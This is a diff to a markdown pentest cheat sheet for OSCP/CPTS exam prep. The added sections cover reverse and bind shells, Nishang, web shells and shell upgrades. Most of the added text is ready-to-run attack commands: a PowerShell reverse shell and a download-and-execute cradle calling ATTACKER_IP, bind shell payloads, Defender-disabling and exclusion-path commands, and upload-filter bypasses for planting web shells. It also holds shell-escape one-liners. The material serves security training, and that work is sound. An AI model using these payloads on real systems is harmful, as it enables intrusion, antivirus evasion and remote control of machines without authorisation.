@@ -12,11 +12,12 @@ Related: [[post_exploitation]] (stabilising in depth) · [[metasploit_msfvenom]]
 - [[#Before You Fire Anything|Before You Fire Anything]] — [[#2. Where does your payload run?|where it runs]] · [[#3. What's installed on the target?|what to choose]] · [[#4. Will the characters survive the trip?|encoding]] · [[#Blind? Prove execution before sending a shell|blind check]] · [[#Using revshells.com|revshells.com]]
 - [[#Concepts|Concepts]] — [[#Reverse vs Bind|reverse vs bind]] · [[#Staged vs Stageless (msfvenom payloads)|staged vs stageless]] · [[#Cert scope — OSCP vs CPTS|cert scope]]
 - [[#Listeners|Listeners]]
-- [[#Reverse Shell One-Liners|Reverse Shell One-Liners]] — [[#Bash|bash]] · [[#Netcat|nc]] · [[#Python|python]] · [[#PowerShell (Windows)|powershell]] · [[#Perl / PHP / Ruby|perl/php/ruby]]
+- [[#Reverse Shell One-Liners|Reverse Shell One-Liners]] — [[#Bash|bash]] · [[#Netcat|nc]] · [[#Python|python]] · [[#PowerShell (Windows)|powershell]] · [[#Nishang — Invoke-PowerShellTcp (reverse or bind)|nishang]] · [[#Perl / PHP / Ruby|perl/php/ruby]]
+- [[#Bind Shells|Bind Shells]]
 - [[#msfvenom — Quick Payloads|msfvenom — Quick Payloads]]
 - [[#Writing a Payload File Cleanly (no quoting hell)|Writing a Payload File Cleanly]]
-- [[#Web Shells|Web Shells]] — [[#PHP|PHP]] · [[#ASPX (IIS / .NET)|ASPX]] · [[#JSP (Tomcat / Java)|JSP]] · [[#Upgrading a Web Shell to a Reverse Shell|upgrade to revshell]]
-- [[#Upgrading a Shell — from "dumb" to a full TTY|Upgrading a Shell (PTY / TTY)]] — [[#Method 2 — Python PTY + stty (the classic, memorise this)|python + stty]] · [[#Method 3 — no Python: other ways to get a PTY|no python]] · [[#Method 4 — socat (the most stable shell)|socat]] · [[#Method 5 — rlwrap (arrow keys + history, any OS)|rlwrap]] · [[#Windows shells|Windows]] · [[#Upgrade — at a glance|at a glance]]
+- [[#Web Shells|Web Shells]] — [[#Upload filter blocks your shell? Quick bypasses|upload bypass]] · [[#PHP|PHP]] · [[#ASPX (IIS / .NET)|ASPX]] · [[#JSP (Tomcat / Java)|JSP]] · [[#Upgrading a Web Shell to a Reverse Shell|upgrade to revshell]]
+- [[#Upgrading a Shell — from "dumb" to a full TTY|Upgrading a Shell (PTY / TTY)]] — [[#Method 2 — Python PTY + stty (the classic, memorise this)|python + stty]] · [[#Method 3 — no Python: other ways to get a PTY|no python]] · [[#Method 4 — socat (the most stable shell)|socat]] · [[#Method 5 — rlwrap (arrow keys + history, any OS)|rlwrap]] · [[#Windows shells|Windows]] · [[#From Meterpreter — PTY shell|from Meterpreter]] · [[#Upgrade — at a glance|at a glance]]
 - [[#Troubleshooting|Troubleshooting]]
 - [[#Exam Tips (CPTS / OSCP)|Exam Tips]]
 
@@ -133,7 +134,7 @@ python3 -m http.server 8000               # or:                          curl ht
 |Type|Who connects|When to use|
 |---|---|---|
 |**Reverse shell**|Target connects back to you|Default — works through NAT and most firewalls (outbound is rarely blocked)|
-|**Bind shell**|You connect to the target|Target can't make outbound connections, but you can reach a port on it|
+|**Bind shell**|You connect to the target|Target can't make outbound connections, but you can reach a port on it → [[#Bind Shells]]|
 |**Web shell**|You send commands over HTTP|You can write a file the web server executes; good stepping stone to a reverse shell|
 
 ### Staged vs Stageless (msfvenom payloads)
@@ -200,8 +201,7 @@ nc -e /bin/bash ATTACKER_IP 4444
 # Without -e (OpenBSD netcat — most modern distros) — a named pipe stands in for -e
 rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc ATTACKER_IP 4444 > /tmp/f
 
-# Bind shell (target listens, you connect with: nc <target_ip> 8080)
-rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc -lvnp 8080 > /tmp/f
+# Bind shell version (target listens, you connect) → see Bind Shells below
 ```
 
 > **How the mkfifo shell works:** `/tmp/f` is a pipe. Whatever arrives from your nc is written into it, `cat` feeds it to `/bin/sh`, and the shell's output goes back out through nc — a loop that recreates `-e`. **`nc -e` is stripped from most modern netcat**, so this is usually the one you need; `nc -h` tells you which variant you have.
@@ -218,10 +218,56 @@ python3 -c 'import socket,os,pty;s=socket.socket();s.connect(("ATTACKER_IP",4444
 ### PowerShell (Windows)
 
 ```powershell
+# ── TARGET MACHINE — from cmd.exe / command injection / Run dialog → wrapper + double quotes ──
 powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('ATTACKER_IP',4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
 ```
 
-> **Defender/AMSI often blocks this exact string.** Alternatives: upload `nc.exe` and run `nc.exe ATTACKER_IP 4444 -e cmd`, or use an msfvenom `shell_reverse_tcp` `.exe`. For passing it through a web shell, base64-encode it for `-EncodedCommand` (UTF-16LE): `echo -n '<ps one-liner>' | iconv -t UTF-16LE | base64 -w0` → `powershell -enc <b64>`.
+> **Already at a `PS>` prompt?** Paste only what's **inside** the double quotes (starting `$client = New-Object …` and ending `$client.Close()`), without `powershell -nop -c "` and the closing `"`.
+
+**What the one-liner does** (so you can fix or adapt it):
+
+|Part|Does|
+|---|---|
+|`powershell -nop -c "…"`|Start PowerShell from cmd, skip the user profile (`-nop`), run the code in quotes (`-c`)|
+|`New-Object System.Net.Sockets.TCPClient('IP',PORT)`|Connect to your listener. **The only part you change**|
+|`$stream.Read(…)` loop|Read each command you type|
+|`iex $data 2>&1 \| Out-String`|**Run** it (`iex` = Invoke-Expression) and capture output + errors as text|
+|`'PS ' + (pwd).Path + '> '`|Build the `PS C:\…>` prompt you see|
+|`$stream.Write(…)`|Send the result back to you|
+
+> **Defender/AMSI often blocks this exact string**, because it's public and well known. Alternatives: upload `nc.exe` and run `nc.exe ATTACKER_IP 4444 -e cmd`, or use an msfvenom `shell_reverse_tcp` `.exe`. For passing it through a web shell, base64-encode it for `-EncodedCommand` (UTF-16LE): `echo -n '<ps one-liner>' | iconv -t UTF-16LE | base64 -w0` → `powershell -enc <b64>`.
+
+**Blocked with `This script contains malicious content and has been blocked by your antivirus software`?** That's Defender. Options:
+
+```powershell
+# ── TARGET MACHINE (PowerShell) ───────────────────────────────
+Get-MpComputerStatus | select RealTimeProtectionEnabled, AntivirusEnabled   # is Defender on?
+Get-MpPreference | select -Expand ExclusionPath                           # folders Defender ignores → put your tools there
+
+# Only if you're ALREADY local admin (elevated PowerShell): switch real-time protection off
+Set-MpPreference -DisableRealtimeMonitoring $true
+```
+
+> Turning Defender off needs **admin** rights, so it's not a way to get your **first** shell, only a way to run more tools once you're admin. It's loud: note it in the report and switch it back on at the end (`$false`). Not admin yet → use `nc.exe`, an msfvenom `.exe` or another method instead.
+
+### Nishang — Invoke-PowerShellTcp (reverse or bind)
+
+The same shell as the one-liner, as a ready-made script from the **Nishang** collection (on Kali: `/usr/share/nishang/`). Cleaner output than the one-liner and it also does **bind** shells.
+
+```bash
+# ── ATTACKER MACHINE ──────────────────────────────────────────
+cp /usr/share/nishang/Shells/Invoke-PowerShellTcp.ps1 ./shell.ps1
+echo 'Invoke-PowerShellTcp -Reverse -IPAddress ATTACKER_IP -Port 4444' >> shell.ps1   # call it at the end → runs on load
+python3 -m http.server 8000
+nc -lvnp 4444
+```
+
+```powershell
+# ── TARGET MACHINE — download and run in memory ───────────────
+powershell -nop -c "IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8000/shell.ps1')"
+```
+
+> **Bind version:** append `Invoke-PowerShellTcp -Bind -Port 7777` instead, then `nc -nv <target_IP> 7777`. Defender knows Nishang too, so expect the same AMSI blocks.
 
 ### Windows — nc.exe
 
@@ -249,6 +295,71 @@ ruby -rsocket -e 'exit if fork;c=TCPSocket.new("ATTACKER_IP","4444");while(cmd=c
 |Already have a webshell / RCE|bash payload through `?cmd=` with `--data-urlencode` (not a PHP revshell file)|
 |Windows|`nc.exe -e cmd` → PowerShell one-liner → msfvenom exe|
 |Lots of options|[revshells.com](https://www.revshells.com/) generates all of these for your IP/port|
+
+---
+
+## Bind Shells
+
+The **target listens** on a port and **you connect** to it. The reverse of a reverse shell.
+
+**Use it when** the target **can't connect out** to you (egress blocked, or no route back through a pivot / SOCKS proxy on CPTS), but **you can reach a port on it**.
+
+**Why it's the second choice:** the connection comes **in** to the target, so host firewalls (ufw, iptables, Windows Firewall) and network firewalls/NAT often block it. A reverse shell goes **out**, which is usually allowed.
+
+> **A listener alone is not a shell.** `nc -lvnp 7777` on the target plus `nc -nv <target> 7777` from you only passes **text** between two terminals (HTB's "Hello Academy" demo). It becomes a shell when the listener **runs a shell** and connects it to the socket, as in the payloads below.
+
+### Step 1 — Start the bind payload on the target
+
+Pick one that uses something installed on the target (`which nc ncat python3 socat`). Use a **high port** (> 1024: no root needed).
+
+```bash
+# ── TARGET MACHINE (Linux) ────────────────────────────────────
+# nc WITHOUT -e (OpenBSD — most distros): named pipe, same trick as the reverse version
+rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/bash -i 2>&1 | nc -l <MACHINE_IP> 7777 > /tmp/f
+#   OpenBSD nc: nc -l <ip> <port> (HTB's form) · traditional nc: nc -lvnp 7777 instead
+
+# nc / ncat WITH -e
+nc -lvnp 7777 -e /bin/bash
+ncat -lvnp 7777 -e /bin/bash
+
+# Python — also gives a PTY (half-upgraded from the start)
+python3 -c 'import socket,os,pty;s=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind(("0.0.0.0",7777));s.listen(1);c,a=s.accept();[os.dup2(c.fileno(),f) for f in (0,1,2)];pty.spawn("/bin/bash")'
+
+# socat — full TTY (connect with the socat command in Step 2)
+socat TCP-LISTEN:7777,reuseaddr EXEC:'bash -li',pty,stderr,setsid,sigint,sane
+```
+
+```powershell
+# ── TARGET MACHINE (Windows) ──────────────────────────────────
+C:\Windows\Temp\nc.exe -lvnp 7777 -e cmd.exe       # upload nc.exe first → [[file_transfers]]
+#   PowerShell bind: Nishang Invoke-PowerShellTcp -Bind -Port 7777 (see Nishang above) · revshells.com → Bind tab
+```
+
+> `0.0.0.0` = listen on **every** interface. HTB's example binds to the target's own IP (`nc -l 10.129.41.200 7777`), which also works, but only on that one interface.
+
+### Step 2 — Connect from your machine
+
+```bash
+# ── ATTACKER MACHINE ──────────────────────────────────────────
+nc -nv <target_IP> 7777                          # nc / ncat / python / Windows binds
+#   Connection to 10.129.41.200 7777 port [tcp/*] succeeded!   then the target's prompt
+socat FILE:`tty`,raw,echo=0 TCP:<target_IP>:7777  # socat bind → full TTY straight away
+proxychains nc -nv <internal_IP> 7777            # through a SOCKS pivot (CPTS) → [[pivoting]]
+```
+
+Then upgrade it like any other shell → [[#Upgrading a Shell — from "dumb" to a full TTY|Upgrading a Shell]].
+
+### Troubleshooting
+
+|Symptom|Cause|Fix|
+|---|---|---|
+|`Connection refused`|Nothing listening: payload didn't start, wrong port, or it exited|Check on the target: `ss -tlnp \| grep 7777`|
+|Hangs, then times out|A **firewall** drops the incoming connection|`nmap -p 7777 <target>` → `filtered` = blocked. Try another port (80/443/8080 if free), or use a reverse shell|
+|Connects, no prompt|Shell is there, just not echoing a prompt|Type `id` + Enter|
+|Works once, then gone|Most binds accept **one** connection and exit|Restart the payload. socat: add `,fork` to `TCP-LISTEN` for repeat connections|
+|`nc: invalid option -- 'e'`|OpenBSD netcat|The mkfifo version|
+
+> **A bind shell is open to anyone who can reach that port**, not just you. Kill it as soon as you have a better shell, and list it in the report's cleanup section → [[reporting]].
 
 ---
 
@@ -359,7 +470,33 @@ ls /usr/share/webshells/            # php, asp, aspx, jsp, perl…
 cp /usr/share/webshells/php/php-reverse-shell.php .     # PentestMonkey — edit $ip and $port
 ```
 
+**Laudanum** (`/usr/share/laudanum/`: asp, aspx, jsp, php…, also on Pwnbox): ready-made shells in many languages, e.g. `cp /usr/share/laudanum/aspx/shell.aspx .` for IIS.
+
+> ⚠️ **Edit the allowed-IP list first.** Laudanum shells only answer requests from IPs listed in the file (`allowedIps` / `$allowedIPs`, default `127.0.0.1` / `::1`). Add **your tun0 IP**, or the uploaded shell just shows a blank or error page. Read the comments at the top of each file before using it.
+
+**Antak** (`/usr/share/nishang/Antak-WebShell/antak.aspx`): an ASPX shell for **IIS** that runs **PowerShell**, with buttons for upload/download and running scripts. It shows a **login page**: set your own user/password around line 14 of the file before uploading (defaults: `Disclaimer` / `ForLegitUseOnly`).
+
 > PentestMonkey's `php-reverse-shell.php` uses `proc_open` with proper stream handling — far more reliable than the fd-3 `exec("/bin/sh -i <&3…")` one-liner. Rename to a bypass extension (`.phtml`/`.php5`) if the upload filter blocks `.php`.
+
+### Upload filter blocks your shell? Quick bypasses
+
+Many upload forms only check **what the browser claims** the file is. Intercept the upload in **Burp** (Proxy → Intercept on, browser proxy `127.0.0.1:8080`), change the request, then Forward:
+
+|Filter checks…|Bypass|
+|---|---|
+|**Content-Type** header (`application/x-php` rejected)|Change it to `Content-Type: image/gif` (or `image/png`, `image/jpeg`). Keep the `.php` name and content|
+|**Extension** blacklist (`.php` blocked)|`.phtml`, `.php5`, `.php7`, `.phar` (PHP) · `.aspx` → `.asp`, `.asa`, `.cer` (IIS)|
+|**File content** ("is it really an image?")|Start the file with the GIF magic bytes: `GIF89a;` on the first line, then `<?php … ?>`|
+
+Same without Burp: curl lets you set the type yourself:
+
+```bash
+curl -F "<field>=@shell.php;type=image/gif" http://<target>/upload.php    # <field> = the form's file input name (see page source / Burp)
+```
+
+> **Then find where it landed** (e.g. HTB's rConfig: `/images/vendor/<name>.php`): check the page source of where the image is shown, or `gobuster` the upload folder. Upload filters in depth come in HTB's _File Upload Attacks_ module.
+
+> **Web shells get deleted** (cleanup jobs, other users), and they're clumsy (one command per request, `&&` may not work). Use one to launch a **reverse shell** straight away (below), then delete the uploaded file, and note its name, path and MD5 for the report → [[reporting]].
 
 ### PHP
 
@@ -549,13 +686,25 @@ Replace **Step 1** of Method 2 with one of these, then do Steps 2–5 the same w
 
 ```bash
 # ── TARGET MACHINE ────────────────────────────────────────────
-script -qc /bin/bash /dev/null          # util-linux 'script' — present on almost every Linux
+script -qc /bin/bash /dev/null          # util-linux 'script' — present on almost every Linux → REAL PTY
 script /dev/null -c bash                # same, other argument order (some versions want this)
-perl -e 'exec "/bin/bash";'             # perl present
-/bin/bash -i                            # interactive shell — not a real PTY, but better prompts
 ```
 
 > `script` normally records a terminal session to a file; pointing it at `/dev/null` just gives you its PTY without saving anything.
+
+**Other ways to start a shell** (HTB lists these). They start a new `sh`/`bash` but give **no PTY**, so they don't replace Step 1. Use them to get **out of a restricted shell** (rbash, a menu, a limited app) or when a sudo/SUID binary lets you run one of them (privesc → [[linux]] GTFOBins):
+
+|Have|Command|
+|---|---|
+|sh/bash|`/bin/sh -i` (interactive prompt; "no job control" is normal)|
+|perl|`perl -e 'exec "/bin/sh";'`|
+|ruby|`ruby -e 'exec "/bin/sh"'`|
+|lua|`lua -e 'os.execute("/bin/sh")'`|
+|awk|`awk 'BEGIN {system("/bin/sh")}'`|
+|find|`find . -exec /bin/sh \; -quit`|
+|vim|`vim -c ':!/bin/sh'` · or inside vim: `:set shell=/bin/sh` then `:shell`|
+
+> HTB writes some of these as `perl: exec "/bin/sh";` / `ruby: exec "/bin/sh"`: that's the line **inside a script file**. From the command line use the `-e` forms above.
 
 ---
 
@@ -642,6 +791,20 @@ run
 #   quick version: sessions -u <id>
 ```
 
+### From Meterpreter — PTY shell
+
+The Ctrl+Z / `stty raw -echo; fg` trick **doesn't work inside Meterpreter**: msfconsole owns your terminal, so Ctrl+Z only asks `Background channel?`, and `stty`/`fg` aren't Meterpreter commands. You don't need it. A PTY shell is enough for `su`, `sudo`, scripts and tools:
+
+```bash
+# ── meterpreter > ─────────────────────────────────────────────
+shell -t                                                   # shell with a PTY (if supported)
+#   or:
+shell
+python3 -c 'import pty; pty.spawn("/bin/bash")'            # python2 / python on old boxes
+```
+
+> Use Meterpreter's own `upload` / `download` for files. Back to `meterpreter >`: `exit`, or Ctrl+Z → `y`. Avoid Ctrl+C in this shell, since it can kill the channel.
+
 ---
 
 ### Upgrade — at a glance
@@ -680,7 +843,9 @@ reset                                                # YOUR BOX
 |Your own terminal is broken after the shell closes|Still in raw mode|Type `reset` + Enter (even if you can't see it)|
 |`vim`/`nano` garbled, lines wrap wrongly|`TERM` / window size not set|`export TERM=xterm-256color` · `stty rows R columns C`|
 |`sudo -l`/`su` says auth failure with right password|No TTY|Stabilise first|
-|Windows one-liner silently fails|Defender/AMSI blocked it|`nc.exe -e cmd`, msfvenom `.exe`, or `-EncodedCommand`|
+|`stty: Unknown command` / `fg: current: no such job` (in Meterpreter)|Ctrl+Z trick doesn't work through Meterpreter|Not needed: `shell -t` or `shell` + python pty → [[#From Meterpreter — PTY shell]]|
+|Windows one-liner silently fails|Defender/AMSI blocked it|`nc.exe -e cmd`, msfvenom `.exe`, or `-EncodedCommand`. Already admin → `Set-MpPreference -DisableRealtimeMonitoring $true`|
+|Pasting into an RDP session (Pwnbox) does nothing or mangles the command|The browser/RDP clipboard is unreliable|Paste into **Notepad** on the target first, then copy from there into cmd/PowerShell|
 |Reverse shell won't route (pivot/CPTS)|Target can't reach your `tun0` through the proxy|Bind shell + `proxychains`, or catch on the pivot host|
 
 ---
